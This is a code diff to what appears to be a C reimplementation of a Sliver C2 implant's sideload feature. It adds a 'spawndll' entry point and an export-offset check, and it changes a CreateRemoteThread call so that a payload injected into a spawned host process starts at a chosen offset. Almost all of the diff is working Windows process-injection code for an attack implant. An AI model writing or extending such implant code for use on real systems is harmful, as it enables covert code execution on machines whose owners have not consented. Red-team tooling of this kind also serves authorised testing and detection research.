@@ -105,8 +105,8 @@ static void drain_eof(HANDLE h, sliver_buf_t *out) {
   }
 }
 
-int sliver_sideload_run(const sliver_sideload_req_t *req, sliver_buf_t *captured, sliver_buf_t *err,
-                        uint32_t *pid, uint32_t *status) {
+static int spawn_dll_run(const sliver_sideload_req_t *req, sliver_buf_t *captured, sliver_buf_t *err,
+                         uint32_t *pid, uint32_t *status) {
   char cmdline[4096];
   size_t clen = 0;
   char argcopy[1024];
@@ -140,6 +140,10 @@ int sliver_sideload_run(const sliver_sideload_req_t *req, sliver_buf_t *captured
   }
   if (req->data == NULL || req->data_len == 0) {
     set_err(err, "sideload: Data is required");
+    return SLIVER_SIDELOAD_FAILED;
+  }
+  if (req->offset >= req->data_len) {
+    set_err(err, "spawndll: export offset is outside the payload");
     return SLIVER_SIDELOAD_FAILED;
   }
 
@@ -253,10 +257,13 @@ int sliver_sideload_run(const sliver_sideload_req_t *req, sliver_buf_t *captured
   }
   {
     DWORD tid = 0;
-    hthread = CreateRemoteThread(hproc, NULL, 0, (LPTHREAD_START_ROUTINE)remote, remote_arg, 0, &tid);
-    LOG_DEBUG("sideload: host pid %u thread %u remote %p len %u arg %p kill %d (CreateRemoteThread=%p)",
-              (unsigned)pi.dwProcessId, (unsigned)tid, remote, (unsigned)req->data_len, remote_arg,
-              req->kill, (void *)hthread);
+    hthread = CreateRemoteThread(hproc, NULL, 0,
+                                 (LPTHREAD_START_ROUTINE)((unsigned char *)remote + req->offset),
+                                 remote_arg, 0, &tid);
+    LOG_DEBUG("sideload: host pid %u thread %u remote %p offset %u len %u arg %p kill %d "
+              "(CreateRemoteThread=%p)",
+              (unsigned)pi.dwProcessId, (unsigned)tid, remote, (unsigned)req->offset,
+              (unsigned)req->data_len, remote_arg, req->kill, (void *)hthread);
   }
   if (hthread == NULL) {
     LOG_WARN("sideload: CreateRemoteThread failed (win32 %lu)", (unsigned long)GetLastError());
@@ -340,3 +347,12 @@ done:
   return SLIVER_SIDELOAD_OK;
 }
 
+int sliver_sideload_run(const sliver_sideload_req_t *req, sliver_buf_t *captured, sliver_buf_t *err,
+                        uint32_t *pid, uint32_t *status) {
+  return spawn_dll_run(req, captured, err, pid, status);
+}
+
+int sliver_spawndll_run(const sliver_sideload_req_t *req, sliver_buf_t *captured, sliver_buf_t *err,
+                        uint32_t *pid, uint32_t *status) {
+  return spawn_dll_run(req, captured, err, pid, status);
+}
